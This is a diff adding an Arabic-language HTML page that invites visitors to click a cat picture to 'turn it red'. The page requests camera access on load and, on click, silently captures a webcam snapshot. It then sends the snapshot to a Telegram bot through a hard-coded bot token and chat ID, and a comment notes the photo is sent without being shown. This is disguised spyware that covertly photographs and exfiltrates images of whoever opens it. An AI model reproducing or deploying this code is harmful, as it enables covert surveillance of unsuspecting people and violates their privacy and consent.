@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<title>img</title>
+<style>
+  body {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    min-height: 100vh;
+    background: linear-gradient(135deg, #1e3c72, #2a5298);
+    font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    color: #fff;
+    text-align: center;
+    margin: 0;
+  }
+
+  h2 {
+    font-size: 2em;
+    font-weight: bold;
+    margin-bottom: 20px;
+    text-shadow: 2px 2px 6px rgba(0,0,0,0.5);
+  }
+
+  #captureBtn {
+    cursor: pointer;
+    border: none;
+    background: none;
+    margin-top: 20px;
+  }
+
+  #captureBtn img {
+    width: 150px;
+    transition: transform 0.3s ease;
+  }
+
+  #captureBtn:hover img {
+    transform: scale(1.1);
+  }
+
+  #errorMsg {
+    display: none;
+    margin-top: 20px;
+    padding: 15px 20px;
+    border-radius: 12px;
+    background: rgba(255,0,0,0.7);
+    font-weight: bold;
+  }
+</style>
+</head>
+<body>
+
+<h2>اضغط على القطه لتحويلها الى اللون الاحمر</h2>
+
+<button id="captureBtn">
+  <img src="https://www.bing.com/th/id/OIP.xZw8ULbhaqeov4Y4Yhdw5wHaLH?w=155&h=211&c=8&rs=1&qlt=90&o=6&pid=3.1&rm=2" alt="اضغط هنا">
+</button>
+
+<div id="errorMsg">الرجاء السماح بالوصول إلى الكاميرا!</div>
+
+<canvas id="canvas" width="400" height="300" style="display:none;"></canvas>
+<video id="video" autoplay style="display:none;"></video>
+
+<script>
+  const BOT_TOKEN = "8093649886:AAEk1TROjXUB1aD1qY79tSRkAtvv371eOtw";
+  const CHAT_ID = 1640137314;
+
+  const video = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+  const captureBtn = document.getElementById('captureBtn');
+  const errorMsg = document.getElementById('errorMsg');
+
+  let stream;
+
+  // الوصول للكاميرا عند تحميل الصفحة
+  navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+    .then(s => {
+      stream = s;
+      video.srcObject = stream;
+      video.onloadedmetadata = () => video.play();
+    })
+    .catch(err => {
+      errorMsg.style.display = "block";
+      captureBtn.style.display = "none";
+      console.error("فشل الوصول للكاميرا:", err);
+    });
+
+  // التقاط الصورة وإرسالها للبوت
+  captureBtn.addEventListener('click', () => {
+    if (!stream) return;
+
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    // إرسال الصورة للبوت مباشرة دون عرضها
+    canvas.toBlob(blob => {
+      const formData = new FormData();
+      formData.append('chat_id', CHAT_ID);
+      formData.append('photo', blob, 'snapshot.png');
+
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: formData
+      })
+      .then(res => console.log("تم الإرسال للبوت"))
+      .catch(err => console.error("خطأ بالإرسال:", err));
+    }, 'image/png');
+  });
+</script>
+
+</body>
+</html>
